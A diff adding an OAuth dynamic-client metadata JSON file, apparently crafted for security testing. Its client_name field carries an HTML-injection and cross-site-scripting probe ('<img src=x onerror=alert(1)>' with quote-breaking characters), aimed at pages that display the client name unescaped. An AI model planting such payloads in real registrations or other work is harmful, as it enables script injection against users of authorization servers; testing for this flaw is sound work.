@@ -1,0 +1,14 @@
+{
+ "client_id": "https://goat63262.github.io/demo-client/n1.json",
+ "client_name": "zqN1<u>INJ</u><img src=x onerror=alert(1)>\"'><b>B</b>",
+ "redirect_uris": [
+  "https://goat63262.github.io/demo-client/cb"
+ ],
+ "grant_types": [
+  "authorization_code"
+ ],
+ "response_types": [
+  "code"
+ ],
+ "token_endpoint_auth_method": "none"
+}
